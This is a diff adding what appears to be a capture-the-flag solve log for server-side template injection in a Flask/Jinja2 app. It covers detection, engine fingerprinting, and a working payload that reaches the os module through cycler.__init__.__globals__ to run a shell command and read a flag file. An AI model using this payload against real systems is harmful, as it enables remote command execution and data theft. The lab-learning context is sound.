@@ -1,0 +1,10 @@
+[*] Detect: arithmetic inside template delimiters
+    {{7*7}}: <h1>Hello 49!</h1>
+[*] Fingerprint: {{7*'7'}} gives 7777777 in Jinja2 but 49 in Twig; then check for Flask's config
+    {{7*'7'}}: <h1>Hello 7777777!</h1>
+    {{config.__class__}}: <h1>Hello <class 'flask.config.Config'>!</h1>
+[*] Jinja2 confirmed. cycler.__init__.__globals__ exposes the os module
+    payload: {{cycler.__init__.__globals__.os.popen('cat secret/ssti_flag.txt').read()}}
+    response: <h1>Hello FLAG{jinja_globals_lead_to_os}
+!</h1>
+[+] FLAG: FLAG{jinja_globals_lead_to_os}
